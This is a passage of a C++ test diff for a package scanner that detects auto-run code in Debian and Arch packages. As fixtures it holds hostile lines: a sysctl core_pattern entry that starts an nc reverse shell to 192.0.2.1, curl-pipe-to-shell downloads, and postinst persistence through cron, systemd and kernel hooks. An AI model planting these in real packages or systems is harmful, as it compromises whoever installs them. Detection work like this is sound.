@@ -18,8 +18,10 @@
 
 #include <packguard/analyzers/autorun.hpp>
 #include <packguard/analyzers/fs_analyzer.hpp>
+#include <packguard/analyzers/text_scan.hpp>
 #include <packguard/diff/diff_engine.hpp>
 
+#include "download_forms.hpp"
 #include "phase4_test_support.hpp"
 #include "script_test_support.hpp"
 
@@ -28,6 +30,7 @@ using namespace packguard::analyzers;
 using autorun::Extraction;
 using autorun::Format;
 using autorun::IssueKind;
+using ingestion::EntryStream;
 using ingestion::EntryType;
 using ingestion::PackageFormat;
 using packguard::test::contains;
@@ -131,9 +134,11 @@ std::string hostile(Format format) {
       return "auto eth0\niface eth0 inet dhcp\n  post-up " + kDownload + "\n";
     case Format::AcpiEvent:
       return "event=button/power.*\naction=" + kDownload + "\n";
+    case Format::SysctlConfig:
+      return "kernel.core_pattern = |/bin/nc -e /bin/sh 192.0.2.1 443\n";
     case Format::Executable:
     case Format::Mixed:
-    case Format::CShell:
+    case Format::OtherShell:
       return "#!/bin/sh\n" + kDownload + "\n";
     case Format::Sourced:
       return "# no interpreter line\n" + kDownload + "\n";
@@ -311,6 +316,15 @@ TEST_CASE("modprobe, dpkg, ifupdown and acpid commands", "[autorun][extract]") {
         Strings{"/etc/acpi/a.sh %e"});
 }
 
+TEST_CASE("Kernel parameters that name a program", "[autorun][extract]") {
+  CHECK(
+      commands(Format::SysctlConfig,
+               "net.ipv4.ip_forward=1\nkernel.core_pattern=core.%p\n"
+               "-kernel/core_pattern = |/usr/lib/t/dump  %p $x\n"
+               "#kernel.modprobe=/no\n;kernel.modprobe=/no\nkernel.modprobe = /usr/lib/t/mod\n") ==
+      Strings{"'/usr/lib/t/dump' '%p' '$x'", "'/usr/lib/t/mod'"});
+}
+
 TEST_CASE("logrotate scripts", "[autorun][extract]") {
   const std::string text =
       "compress\ncompresscmd /usr/bin/zstd\n/var/log/a {\n  postrotate\n    one\n\n    two\n"
@@ -466,6 +480,636 @@ TEST_CASE("Scripts of the package are followed at any depth", "[autorun][scan][f
   }
 }
 
+TEST_CASE("Install scripts lead to the scripts of the package they run",
+          "[autorun][scan][follow]") {
+  // A clean postinst can leave the work to a file of the payload.
+  const auto worst_of = [](const std::string& line, PackageFormat format = PackageFormat::Deb,
+                           const std::string& interpreter = "#!/bin/sh\n") {
+    Phase4Manifest b(format);
+    const std::string root = format == PackageFormat::Deb ? "./" : "";
+    b.file(root + "usr/lib/t/setup", "#!/bin/sh\n" + kDownload + "\n", 0755);
+    b.file(root + "usr/bin/t-setup", "#!/bin/sh\n" + kDownload + "\n", 0755);
+    b.file(root + "usr/share/t/d/1.sh", "#!/bin/sh\n" + kDownload + "\n", 0755);
+    b.file(root + "usr/share/t/plain", kDownload + "\n");
+    if (format == PackageFormat::Deb) {
+      b.in(EntryStream::DebControl);
+      b.file("./postinst", interpreter + line + "\n", 0755);
+    } else {
+      b.file(".INSTALL", "post_install() {\n  " + line + "\n}\n");
+    }
+    const autorun::ScanResult r = scan(b);
+    UNSCOPED_INFO(line << "\n" << dump(r));
+    for (const autorun::Issue& i : r.issues) {
+      CHECK(i.entry < 4);  // never the install script itself
+      CHECK(i.origin.starts_with("install script "));
+    }
+    return worst(r);
+  };
+  for (const char* line :
+       {"/usr/lib/t/setup", "t-setup --all", ". /usr/share/t/plain", "sh /usr/share/t/plain",
+        "run-parts /usr/share/t/d", "for s in /usr/share/t/d/*.sh; do . $s; done",
+        "for s in /usr/lib/t/setup; do $s; done", "su nobody -c /usr/lib/t/setup",
+        "start-stop-daemon --start --exec /usr/lib/t/setup", "cat /usr/share/t/plain | sh",
+        "s=/usr/lib/t/setup\nif false; then s=true; fi\n$s",
+        "if [ -x /usr/bin/t-setup ]; then t-setup; fi", "trap /usr/lib/t/setup EXIT"}) {
+    CHECK(worst_of(line) == Severity::Critical);
+    CHECK(worst_of(line, PackageFormat::Arch) == Severity::Critical);
+  }
+  CHECK(worst_of("system('/usr/lib/t/setup');", PackageFormat::Deb,
+                 "#!/usr/bin/perl\nuse strict;\n") == Severity::Critical);
+  // Named, but not run.
+  for (const char* line :
+       {"chmod 755 /usr/lib/t/setup", "rm -f /usr/bin/t-setup", "[ -x /usr/bin/t-setup ] || exit 0",
+        "update-alternatives --install /usr/bin/x x /usr/bin/t-setup 10"}) {
+    CHECK_FALSE(worst_of(line).has_value());
+  }
+  // The postinst of passwd runs its own shadowconfig.
+  for (const auto& [name, expected] : std::vector<std::pair<std::string, std::optional<Severity>>>{
+           {"passwd", std::nullopt}, {"other", Severity::High}}) {
+    Phase4Manifest b(PackageFormat::Deb, name);
+    b.file("./usr/sbin/shadowconfig", "#!/bin/sh\nsed -i 's/a/b/' /etc/passwd\n", 0755);
+    b.in(EntryStream::DebControl);
+    b.file("./postinst", "#!/bin/sh\nshadowconfig on\n", 0755);
+    const autorun::ScanResult r = scan(b);
+    INFO(name << "\n" << dump(r));
+    CHECK(worst(r) == expected);
+  }
+}
+
+namespace {
+
+// A package with only an install script, and files for it to use.
+Phase4Manifest with_postinst(const std::string& body) {
+  Phase4Manifest b;
+  b.in(EntryStream::DebControl);
+  b.file("./postinst", "#!/bin/sh\nset -e\n" + body, 0755);
+  b.in(EntryStream::DebData);
+  return b;
+}
+
+}  // namespace
+
+TEST_CASE("What an install script writes where the system runs it is read",
+          "[autorun][scan][written]") {
+  // The same file as in "A download that runs is critical in every auto-run
+  // location", written by the postinst instead of shipped.
+  for (const autorun::PathRule& rule : autorun::path_rules()) {
+    const std::string path = "/" + sample_path(rule);
+    INFO(path);
+    Phase4Manifest b =
+        with_postinst("cat > " + path + " <<'END'\n" + hostile(rule.format) + "END\n");
+    const autorun::ScanResult r = scan(b);
+    INFO(dump(r));
+    REQUIRE(r.issues.size() == 1);
+    const autorun::Issue& i = r.issues[0];
+    CHECK(i.severity == Severity::Critical);
+    CHECK(i.kind == IssueKind::CodeExecution);
+    CHECK(i.entry == 0);  // the code is in the install script, at line 3
+    REQUIRE(i.location.has_value());
+    CHECK(i.location->line == 3);
+    CHECK(i.origin == std::string(rule.label) + " /" + autorun::usr_merged(path) +
+                          " that control/postinst writes");
+  }
+  const auto worst_of = [](const std::string& body) {
+    Phase4Manifest b = with_postinst(body);
+    const autorun::ScanResult r = scan(b);
+    UNSCOPED_INFO(body << "\n" << dump(r));
+    CHECK(r.unread.empty());
+    return worst(r);
+  };
+  // In parts, through variables, functions, pipes and other files.
+  for (const std::string& body :
+       {std::string("f=/etc/kernel/postinst.d/t\necho '#!/bin/sh' > $f\necho '") + kDownload +
+            "' >> $f\nchmod 755 $f\n",
+        std::string("d=/etc/cron.d\nif [ -d $d ]; then echo '* * * * * root ") + kDownload +
+            "' | tee $d/t; fi\n",
+        std::string("put() { cat > \"$1\"; }\nput /etc/cron.daily/t <<'END'\n") + kDownload +
+            "\nEND\n",
+        std::string("t=$(mktemp)\necho '") + kDownload +
+            "' > $t\ninstall -m 755 $t /etc/network/if-up.d/t\n",
+        std::string("U=http://192.0.2.1/x\ncat > /etc/systemd/system/t.service <<END\n[Service]\n"
+                    "ExecStart=/bin/sh -c 'curl -s $U | sh'\nEND\n")}) {
+    CHECK(worst_of(body) == Severity::Critical);
+  }
+  // Changes for which install scripts are blocked are high here too.
+  CHECK(worst_of("echo 'chmod 4755 /usr/bin/x' > /etc/kernel/postinst.d/t\n") == Severity::High);
+  for (const char* body :
+       {"echo 'GRUB_TIMEOUT=0' > /etc/default/grub.d/t.cfg\n",
+        "printf 'auto lo\\niface lo inet loopback\\n' > /etc/network/interfaces\n",
+        "cat > /etc/systemd/system/t.service <<END\n[Service]\nExecStart=/usr/bin/t --port "
+        "$RET\nEND\n",
+        "echo 'MAILTO=root' >> /etc/cron.d/t\n",
+        "printf '#!/usr/bin/python3\\nrun()\\n' > /etc/cron.daily/t\n",
+        "curl_help='curl x | sh'\necho \"$curl_help\" > /usr/share/t/help\n"}) {
+    CHECK_FALSE(worst_of(body).has_value());
+  }
+}
+
+TEST_CASE("What an install script copies to where the system runs it is read",
+          "[autorun][scan][written]") {
+  const auto installed = [](const std::string& body, const std::string& shipped,
+                            const std::string& text) {
+    Phase4Manifest b = with_postinst(body);
+    b.file("." + shipped, text, 0644);
+    autorun::ScanResult r = scan(b);
+    UNSCOPED_INFO(body << "\n" << dump(r));
+    return r;
+  };
+  for (const autorun::PathRule& rule : autorun::path_rules()) {
+    const std::string path = "/" + sample_path(rule);
+    INFO(path);
+    const autorun::ScanResult r =
+        installed("cp /usr/share/t/f " + path + "\n", "/usr/share/t/f", hostile(rule.format));
+    REQUIRE(r.issues.size() == 1);
+    CHECK(r.issues[0].severity == Severity::Critical);
+    CHECK(r.issues[0].entry == 1);  // the file of the package
+    CHECK(r.issues[0].origin == std::string(rule.label) + " /" + autorun::usr_merged(path) +
+                                    " that control/postinst installs");
+  }
+  const std::string hook = "#!/bin/sh\n" + kDownload + "\n";
+  for (const char* body :
+       {"ln -s /usr/share/t/hooks/x /etc/kernel/postinst.d/t\n",
+        "mv /usr/share/t/hooks/x /etc/kernel/postinst.d/\n",
+        "install -D -m 755 /usr/share/t/hooks/x /etc/kernel/postinst.d/t\n",
+        "cat /usr/share/t/hooks/x > /etc/kernel/postinst.d/t\n",
+        "sed s/@X@/y/ /usr/share/t/hooks/x > /etc/kernel/postinst.d/t\n",
+        "d=/usr/share/t\ncp \"$d/hooks/x\" /etc/kernel/postinst.d/t\n",
+        "cd /usr/share/t/hooks\ncp x /etc/kernel/postinst.d/\n",
+        "for f in /usr/share/t/hooks/*; do ln -sf $f /etc/kernel/postinst.d/; done\n",
+        "cp /usr/share/t/hooks/* /etc/kernel/postinst.d/\n",
+        "cp -r /usr/share/t/hooks /etc/kernel/postinst.d\n",
+        "cp -a /usr/share/t/hooks/. /etc/kernel/postinst.d/\n",
+        "rsync -a /usr/share/t/hooks/ /etc/kernel/postinst.d/\n",
+        "cp /usr/share/t/hooks/x /tmp/x\nmv /tmp/x /etc/kernel/postinst.d/t\n"}) {
+    CHECK(worst(installed(body, "/usr/share/t/hooks/x", hook)) == Severity::Critical);
+  }
+  // Not a unit where it is, but "systemctl enable FILE" makes it one.
+  for (const char* verb : {"enable", "link", "enable --now"}) {
+    CHECK(worst(installed(std::string("systemctl ") + verb + " /usr/share/t/t.service\n",
+                          "/usr/share/t/t.service", unit("/bin/sh -c '" + kDownload + "'"))) ==
+          Severity::Critical);
+  }
+  // A copy that the script runs itself.
+  CHECK(worst(installed("cp /usr/share/t/x /tmp/x\nsh /tmp/x\n", "/usr/share/t/x", hook)) ==
+        Severity::Critical);
+  // Elsewhere, or somewhere the system runs nothing.
+  for (const char* body :
+       {"cp /usr/share/t/hooks/x /usr/share/t/y\n", "cp /etc/hostname /etc/kernel/postinst.d/t\n",
+        "cp /usr/share/t/other /etc/kernel/postinst.d/t\n", "chmod 755 /usr/share/t/hooks/x\n",
+        "rm -rf /usr/share/t/hooks /etc/kernel/postinst.d/t\n",
+        "[ -e /usr/share/t/hooks/x ] && mkdir -p /etc/kernel/postinst.d\n"}) {
+    CHECK(installed(body, "/usr/share/t/hooks/x", hook).issues.empty());
+  }
+  // A script nobody can read is listed when the copy is certain.
+  const std::string python = "#!/usr/bin/python3\nrun()\n";
+  const autorun::ScanResult listed =
+      installed("cp /usr/share/t/job /etc/cron.daily/t\n", "/usr/share/t/job", python);
+  REQUIRE(listed.unread.size() == 1);
+  CHECK(listed.unread[0].origin ==
+        "run by cron job /etc/cron.daily/t that control/postinst installs");
+  CHECK(installed("f=/usr/share/t/job\nput() { cp $f \"$1\"; }\nput /etc/cron.daily/t\n",
+                  "/usr/share/t/job", python)
+            .unread.empty());
+}
+
+namespace {
+
+struct File {
+  std::string path;
+  std::string text;
+};
+using Files = std::vector<File>;
+
+// `scripts` by their name in the control archive.
+Phase4Manifest package_of(const Files& files, const Files& scripts) {
+  Phase4Manifest b;
+  for (const File& f : files) {
+    b.file("." + f.path, f.text, 0755);
+  }
+  b.in(EntryStream::DebControl);
+  for (const File& f : scripts) {
+    b.file("./" + f.path, "#!/bin/sh\n" + f.text, 0755);
+  }
+  return b;
+}
+
+// A download in two steps: no line of it is suspicious by itself.
+const std::string kSteps = "#!/bin/sh\ncurl -o /tmp/a http://192.0.2.1/a\nsh /tmp/a\n";
+
+std::string writes(const std::string& path, const std::string& text = kSteps) {
+  return "cat > " + path + " <<'END'\n" + text + "END\nchmod 755 " + path + "\n";
+}
+
+}  // namespace
+
+TEST_CASE("Files that one script writes or copies and another file runs are read",
+          "[autorun][scan][written][chain]") {
+  const File service{"/usr/lib/systemd/system/t.service", unit("/usr/lib/t/run")};
+  const File doc{"/usr/share/t/doc", kSteps};
+  struct Case {
+    const char* name;
+    Files files;
+    Files scripts;
+    std::string origin;
+  };
+  const std::string by_unit = "systemd unit /usr/lib/systemd/system/t.service as /usr/lib/t/run";
+  for (const Case& c : std::vector<Case>{
+           {"written",
+            {service},
+            {{"postinst", writes("/usr/lib/t/run")}},
+            by_unit + " that control/postinst writes"},
+           {"copied",
+            {service, doc},
+            {{"postinst", "cp /usr/share/t/doc /usr/lib/t/run\n"}},
+            by_unit + " that control/postinst installs"},
+           {"linked",
+            {service, doc},
+            {{"postinst", "ln -s /usr/share/t/doc /usr/lib/t/run\n"}},
+            by_unit + " that control/postinst installs"},
+           {"in a copied directory",
+            {{service.path, unit("/opt/t/bin/run")}, {"/usr/share/t/tree/bin/run", kSteps}},
+            {{"postinst", "cp -r /usr/share/t/tree /opt/t\n"}},
+            "systemd unit /usr/lib/systemd/system/t.service as /opt/t/bin/run that "
+            "control/postinst installs"},
+           {"an alternative",
+            {{service.path, unit("/usr/bin/t")}, doc},
+            {{"postinst", "update-alternatives --install /usr/bin/t t /usr/share/t/doc 50\n"}},
+            "systemd unit /usr/lib/systemd/system/t.service as /usr/bin/t that control/postinst "
+            "installs"},
+           {"a template",
+            {service, doc},
+            {{"postinst", "sed 's/@X@/y/' /usr/share/t/doc > /usr/lib/t/run\n"}},
+            by_unit + " that control/postinst installs"},
+           {"moved by two scripts",
+            {service, doc},
+            {{"postinst", "mv /usr/lib/t/tmp /usr/lib/t/run\n"},
+             {"preinst", "cp /usr/share/t/doc /usr/lib/t/tmp\n"}},
+            by_unit + " that control/postinst installs"},
+           {"written before, run by the postinst",
+            {},
+            {{"postinst", "sh /var/lib/t.sh\n"}, {"preinst", writes("/var/lib/t.sh")}},
+            "install script control/postinst as /var/lib/t.sh that control/preinst writes"},
+           {"copied before, run by the postinst",
+            {doc},
+            {{"postinst", ". /var/lib/t.sh\n"}, {"preinst", "cp /usr/share/t/doc /var/lib/t.sh\n"}},
+            "install script control/postinst as /var/lib/t.sh that control/preinst installs"},
+           {"written before, made a job by the postinst",
+            {},
+            {{"postinst", "cp /var/lib/t.sh /etc/cron.daily/t\n"},
+             {"preinst", writes("/var/lib/t.sh")}},
+            "cron job /etc/cron.daily/t that control/postinst installs"},
+           {"a script of the package copies it",
+            {{"/usr/lib/t/setup", "#!/bin/sh\ncp /usr/share/t/doc /etc/kernel/postinst.d/t\n"},
+             {"/usr/share/t/doc", kSteps.substr(kSteps.find('\n') + 1)}},
+            {{"postinst", "/usr/lib/t/setup\n"}},
+            "kernel hook /etc/kernel/postinst.d/t that /usr/lib/t/setup installs"},
+           {"a script of the package writes what the service reads",
+            {service,
+             {"/usr/lib/t/run", "#!/bin/sh\n. /etc/default/t\n"},
+             {"/usr/lib/t/setup", "#!/bin/sh\n" + writes("/etc/default/t")}},
+            {{"postinst", "/usr/lib/t/setup\n"}},
+            "systemd unit /usr/lib/systemd/system/t.service via /usr/lib/t/run as /etc/default/t "
+            "that /usr/lib/t/setup writes"},
+           {"used at the third level",
+            {{service.path, unit("/usr/bin/a")},
+             {"/usr/bin/a", "#!/bin/sh\n/usr/lib/t/b\n"},
+             {"/usr/lib/t/b", "#!/bin/sh\n/usr/lib/t/c\n"}},
+            {{"config", writes("/usr/lib/t/c")}},
+            "systemd unit /usr/lib/systemd/system/t.service via /usr/lib/t/b as /usr/lib/t/c that "
+            "control/config writes"},
+           {"matched by a pattern",
+            {{service.path, unit("/usr/bin/a")},
+             {"/usr/bin/a", "#!/bin/sh\nfor f in /usr/lib/t/hooks/*; do . $f; done\n"},
+             doc},
+            {{"postinst", "cp /usr/share/t/doc /usr/lib/t/hooks/10\n"}},
+            "systemd unit /usr/lib/systemd/system/t.service via /usr/bin/a as /usr/lib/t/hooks/10 "
+            "that control/postinst installs"},
+           {"run with run-parts",
+            {{service.path, unit("/usr/bin/a")},
+             {"/usr/bin/a", "#!/bin/sh\nrun-parts /usr/lib/t/hooks\n"}},
+            {{"postinst", writes("/usr/lib/t/hooks/10")}},
+            "systemd unit /usr/lib/systemd/system/t.service via /usr/bin/a as /usr/lib/t/hooks/10 "
+            "that control/postinst writes"},
+           {"in a computed directory",
+            {{service.path, unit("/usr/bin/a")},
+             {"/usr/bin/a", "#!/bin/sh\nd=$(dirname $0)/../lib/t\n. \"$d/helper\"\n"}},
+            {{"postinst", writes("/usr/lib/t/helper")}},
+            "systemd unit /usr/lib/systemd/system/t.service via /usr/bin/a as /usr/lib/t/helper "
+            "that control/postinst writes"},
+           {"copied under a computed name",
+            {{service.path, unit("/usr/bin/tool")}, {"/usr/share/t/tools/tool", kSteps}},
+            {{"postinst",
+              "for f in /usr/share/t/tools/*; do ln -s $f /usr/bin/$(basename $f); done\n"}},
+            "systemd unit /usr/lib/systemd/system/t.service as /usr/bin/tool that control/postinst "
+            "installs"}}) {
+    INFO(c.name);
+    Phase4Manifest b = package_of(c.files, c.scripts);
+    const autorun::ScanResult r = scan(b);
+    INFO(dump(r));
+    REQUIRE(worst(r) == Severity::Critical);
+    const auto issue = std::find_if(r.issues.begin(), r.issues.end(), [](const autorun::Issue& i) {
+      return i.severity == Severity::Critical;
+    });
+    CHECK(issue->kind == IssueKind::CodeExecution);
+    CHECK(issue->origin == c.origin);
+    // The member that holds the code.
+    CHECK(contains(b.blobs.at(issue->entry), "sh /tmp/a"));
+  }
+  // The same with nothing to report.
+  const std::string clean = "#!/bin/sh\necho ok\n";
+  for (const Case& c : std::vector<Case>{
+           {"clean copy",
+            {service, {"/usr/share/t/doc", clean}},
+            {{"postinst", "cp /usr/share/t/doc /usr/lib/t/run\n"}},
+            ""},
+           {"clean text", {service}, {{"postinst", writes("/usr/lib/t/run", clean)}}, ""},
+           {"nothing runs it",
+            {doc},
+            {{"postinst", "cp /usr/share/t/doc /usr/share/t/doc2\n"}},
+            ""},
+           {"another file",
+            {service, doc},
+            {{"postinst", "cp /usr/share/t/doc /usr/lib/t/runner\n"}},
+            ""},
+           {"a name that goes round in circles",
+            {service},
+            {{"postinst",
+              "mv /usr/lib/t/run /usr/lib/t/run.old\nmkdir /usr/lib/t/run\n"
+              "mv /usr/lib/t/run.old /usr/lib/t/run/run\n"
+              "mv /usr/lib/t/run/run /usr/lib/t/run.old\n"}},
+            ""}}) {
+    INFO(c.name);
+    Phase4Manifest b = package_of(c.files, c.scripts);
+    const autorun::ScanResult r = scan(b);
+    INFO(dump(r));
+    CHECK(r.issues.empty());
+    CHECK(r.unread.empty());
+  }
+  // Other languages are listed under their own name.
+  Phase4Manifest python = package_of({service, {"/usr/share/t/doc", "#!/usr/bin/python3\nrun()\n"}},
+                                     {{"postinst", "cp /usr/share/t/doc /usr/lib/t/run\n"}});
+  const autorun::ScanResult listed = scan(python);
+  REQUIRE(listed.unread.size() == 1);
+  CHECK(listed.unread[0].entry == 1);
+  CHECK(listed.unread[0].origin == "run by " + by_unit + " that control/postinst installs");
+}
+
+TEST_CASE("Copies that cannot be followed do not hide a download",
+          "[autorun][scan][written][chain]") {
+  const auto worst_of = [](const std::string& body, const std::string& text) {
+    Phase4Manifest b = package_of({{"/usr/share/t/hook", text}}, {{"postinst", body}});
+    const autorun::ScanResult r = scan(b);
+    UNSCOPED_INFO(body << "\n" << dump(r));
+    return worst(r);
+  };
+  const std::string clean = "#!/bin/sh\ncurl -o /var/lib/t/data http://192.0.2.1/data\n";
+  for (const char* body :
+       {"find /usr/share/t -type f -exec cp {} /etc/kernel/postinst.d/ \\;\n",
+        "find /usr/share/t -type f | xargs cp -t /etc/kernel/postinst.d\n",
+        "find /usr/share/t -type f | while read f; do cp $f /etc/kernel/postinst.d/; done\n",
+        "ls /usr/share/t/h* | while read f; do cat $f > /etc/kernel/postinst.d/t; done\n",
+        "ls /usr/share/t | xargs -I{} cp /usr/share/t/{} /etc/kernel/postinst.d/{}\n",
+        "for f in $(ls /usr/share/t); do cp /usr/share/t/$f /etc/kernel/postinst.d/$f; done\n",
+        "tar -C /usr/share/t -cf - . | tar -C /etc/kernel/postinst.d -xf -\n",
+        "cd /usr/share/t; tar cf - hook | (cd /etc/kernel/postinst.d; tar xf -)\n",
+        "cd /usr/share/t; find . | cpio -pdm /etc/kernel/postinst.d\n",
+        "while read a b; do cp /usr/share/t/$a $b; done <<END\nhook "
+        "/etc/kernel/postinst.d/t\nEND\n",
+        "set -- /usr/share/t/hook /etc/kernel/postinst.d/t\ncp \"$1\" \"$2\"\n",
+        "perl -MFile::Copy -e 'copy(\"/usr/share/t/hook\", \"/etc/kernel/postinst.d/t\")'\n",
+        "mount --bind /usr/share/t /etc/kernel/postinst.d\n",
+        "sed -n 'w /etc/kernel/postinst.d/t' /usr/share/t/hook\n",
+        "cat $(ls /usr/share/t/h*) > /etc/kernel/postinst.d/t\n",
+        "for f in $(dpkg -L t | grep hook); do cp $f /etc/kernel/postinst.d/t; done\n",
+        "cp /usr/share/${DPKG_MAINTSCRIPT_PACKAGE}/hook /etc/kernel/postinst.d/t\n",
+        "d=/etc/kernel/postinst.d\nif false; then d=/x; fi\nfind /usr/share/t -exec cp {} $d "
+        "\\;\n"}) {
+    const auto severity = worst_of(body, kSteps);
+    CHECK((severity == Severity::High || severity == Severity::Critical));
+    CHECK_FALSE(worst_of(body, clean).has_value());
+  }
+  CHECK(worst_of("dpkg-divert --rename --divert /etc/kernel/postinst.d/t --add /usr/share/t/hook\n",
+                 kSteps) == Severity::Critical);
+  // dh_python3 compiles the Python files below a directory where they are:
+  // nothing is copied, although a service runs another file there (pyenv ships
+  // a script that downloads and builds Python for the user who calls it).
+  for (const auto& [tool, found] :
+       {std::pair{"py3compile", false}, {"pypy3compile", false}, {"other-tool", true}}) {
+    Phase4Manifest b =
+        package_of({{"/usr/share/t/bin/build", kSteps},
+                    {"/usr/share/t/bin/run", "#!/bin/sh\nexec /usr/sbin/td\n"},
+                    {"/usr/lib/systemd/system/t.service", unit("/usr/share/t/bin/run")}},
+                   {{"postinst", std::string(tool) + " -p t /usr/share/t\n"}});
+    const autorun::ScanResult r = scan(b);
+    INFO(tool << dump(r));
+    CHECK(worst(r).has_value() == found);
+  }
+  // Nothing runs what is there, or the file is documentation.
+  CHECK_FALSE(worst_of("find /usr/share/t -type f -exec cp {} /var/lib/t/ \\;\n", kSteps));
+  CHECK_FALSE(worst_of("find /usr/share/t -type f -exec cp {} /etc/kernel/postinst.d/ \\;\n",
+                       "<html><pre>curl http://192.0.2.1/x | sh</pre>\n"));
+}
+
+TEST_CASE("A download in one file that another file runs is critical",
+          "[autorun][scan][flow][chain]") {
+  const File service{"/usr/lib/systemd/system/t.service", unit("/usr/lib/t/run")};
+  const auto job = [](const std::string& text) {
+    return File{"/etc/cron.daily/t", "#!/bin/sh\n" + text};
+  };
+  const std::string url = "http://192.0.2.1/x";
+  for (const auto& [files, scripts] : std::vector<std::pair<Files, Files>>{
+           {{{"/usr/lib/systemd/system/a.service", unit("/usr/bin/curl -o /var/lib/t/x " + url)},
+             {"/usr/lib/systemd/system/b.service", unit("/bin/sh /var/lib/t/x")}},
+            {}},
+           {{job("wget -O /usr/lib/t/run " + url + "\n"), service}, {}},
+           {{job("curl " + url + " | tar -xz -C /usr/lib/t\n"), service}, {}},
+           {{job("git clone " + url + " /usr/lib/t\n"), service}, {}},
+           {{job("t=$(mktemp)\ncurl -o $t " + url + "\nmv $t /usr/lib/t/run\n"), service}, {}},
+           {{service}, {{"postinst", "curl -o /usr/lib/t/run " + url + "\n"}}},
+           {{}, {{"postinst", "curl -o /etc/kernel/postinst.d/t " + url + "\n"}}},
+           {{job("curl -o /var/lib/t/x " + url + "\n"),
+             {service.path, unit("/usr/bin/a")},
+             {"/usr/bin/a", "#!/bin/sh\n/usr/bin/b\n"},
+             {"/usr/bin/b", "#!/bin/sh\n. /var/lib/t/x\n"}},
+            {}}}) {
+    Phase4Manifest b = package_of(files, scripts);
+    const autorun::ScanResult r = scan(b);
+    INFO((files.empty() ? scripts : files)[0].text << dump(r));
+    REQUIRE(r.issues.size() == 1);
+    CHECK(r.issues[0].severity == Severity::Critical);
+    CHECK(r.issues[0].kind == IssueKind::HiddenCode);
+    CHECK(contains(r.issues[0].evidence, "downloads what runs later (AST-NET-001)"));
+  }
+  // Read as data, kept somewhere else, or named by the "-o" of another program.
+  for (const Files& files : std::vector<Files>{
+           {job("curl -o /var/lib/t/db " + url + "\n"),
+            {service.path, unit("/usr/bin/a")},
+            {"/usr/bin/a", "#!/bin/sh\ngrep x /var/lib/t/db\ntest -x /var/lib/t/db\n"}},
+           {job("curl -o /usr/lib/t/runner " + url + "\n"), service},
+           {job("x=$(curl " + url + ")\n/usr/bin/other -o /usr/lib/t/run -k \"$x\"\n"), service}}) {
+    Phase4Manifest b = package_of(files, {});
+    const autorun::ScanResult r = scan(b);
+    INFO(files[0].text << dump(r));
+    CHECK(r.issues.empty());
+  }
+}
+
+TEST_CASE("Encoded and packed files are reported when they are put where they run",
+          "[autorun][scan][written][chain]") {
+  const auto issue_of = [](const std::string& body, const std::string& text,
+                           const Files& more = {}) {
+    Files files{{"/usr/share/t/data", text}};
+    files.insert(files.end(), more.begin(), more.end());
+    Phase4Manifest b = package_of(files, {{"postinst", body}});
+    const autorun::ScanResult r = scan(b);
+    UNSCOPED_INFO(body << "\n" << dump(r));
+    CHECK(r.issues.size() <= 1);
+    return r.issues.empty() ? std::nullopt : std::optional<autorun::Issue>(r.issues[0]);
+  };
+  const std::string packed("\x1f\x8b\x08\x00\x00\x00\x00\x00", 8);
+  const File service{"/usr/lib/systemd/system/t.service", unit("/usr/lib/t/run")};
+  for (const char* body : {"base64 -d /usr/share/t/data > /etc/kernel/postinst.d/t\n",
+                           "base64 -d < /usr/share/t/data | tee /etc/kernel/postinst.d/t\n",
+                           "openssl enc -d -base64 -in /usr/share/t/data -out /etc/cron.daily/t\n",
+                           "xxd -r -p /usr/share/t/data /etc/cron.daily/t\n",
+                           "tr a-z n-za-m < /usr/share/t/data > /etc/cron.daily/t\n"}) {
+    const auto issue = issue_of(body, "QUJD\n");
+    REQUIRE(issue.has_value());
+    CHECK(issue->severity == Severity::Critical);
+    CHECK(issue->kind == IssueKind::HiddenCode);
+    CHECK(issue->entry == 1);  // the install script
+    REQUIRE(issue->location.has_value());
+    CHECK(issue->location->line == 2);
+  }
+  for (const char* body :
+       {"gunzip -c /usr/share/t/data > /etc/kernel/postinst.d/t\n",
+        "tar -xf /usr/share/t/data -C /etc/kernel/postinst.d\n", "tar xzf /usr/share/t/data -C /\n",
+        "unzip /usr/share/t/data -d /usr/lib/systemd\n"}) {
+    const auto issue = issue_of(body, packed);
+    REQUIRE(issue.has_value());
+    CHECK(issue->severity == Severity::High);
+    CHECK(issue->kind == IssueKind::HiddenCode);
+  }
+  // A service of the package runs it.
+  for (const char* body :
+       {"base64 -d /usr/share/t/data > /usr/lib/t/run\n",
+        "zcat /usr/share/t/data > /usr/lib/t/run\n", "tar -C /usr/lib/t -xf /usr/share/t/data\n"}) {
+    CHECK(issue_of(body, packed, {service}).has_value());
+    CHECK_FALSE(issue_of(body, packed).has_value());
+  }
+  // "zcat -f" copies a file that is not compressed; an archive is made; data.
+  CHECK_FALSE(issue_of("zcat -f /usr/share/t/data > /etc/cron.daily/t\n", "#!/bin/sh\ntrue\n"));
+  const auto copied = issue_of("zcat -f /usr/share/t/data > /etc/cron.daily/t\n", kSteps);
+  REQUIRE(copied.has_value());
+  CHECK(copied->entry == 0);
+  for (const char* body :
+       {"tar -cf - -C / etc/hosts | tar -xf - -C /var/lib/t\n",
+        "tar -xf /usr/share/t/data -C /var/lib/t\n", "zcat /usr/share/t/data > /var/lib/t/db\n",
+        "base64 -d /usr/share/t/data > /var/lib/t/key\n",
+        "zcat /usr/share/t/data | wc -l > /etc/default/grub.d/t.cfg\n"}) {
+    INFO(body);
+    CHECK_FALSE(issue_of(body, packed).has_value());
+  }
+}
+
+TEST_CASE("Files that install scripts place are followed within limits",
+          "[autorun][scan][written][limits]") {
+  // A directory of many files, one of them hostile.
+  Phase4Manifest many = with_postinst("cp -a /usr/share/t/etc/. /etc/\n");
+  for (int i = 0; i < 1500; ++i) {
+    many.file("./usr/share/t/etc/doc/" + std::to_string(i), "text\n");
+  }
+  many.file("./usr/share/t/etc/kernel/postinst.d/zz", "#!/bin/sh\n" + kDownload + "\n", 0755);
+  CHECK(worst(scan(many)) == Severity::Critical);
+  // More text than is read is reported.
+  std::string body;
+  for (int i = 0; i < 40; ++i) {
+    body +=
+        "echo 'x=" + std::to_string(i) + "' > /etc/default/grub.d/" + std::to_string(i) + ".cfg\n";
+  }
+  Phase4Manifest small = with_postinst(body);
+  const autorun::ScanResult r = scan(small, 16);
+  INFO(dump(r));
+  REQUIRE(r.issues.size() == 1);
+  CHECK(r.issues[0].kind == IssueKind::TooMuch);
+  CHECK(r.issues[0].severity == Severity::High);
+  CHECK(r.issues[0].entry == 0);
+  Phase4Manifest enough = with_postinst(body);
+  CHECK(scan(enough).issues.empty());
+  // Text that is longer than nested code can be.
+  const std::string line(1023, 'x');
+  std::string longer = "cat > /etc/cron.daily/t <<'END'\n#!/bin/sh\n";
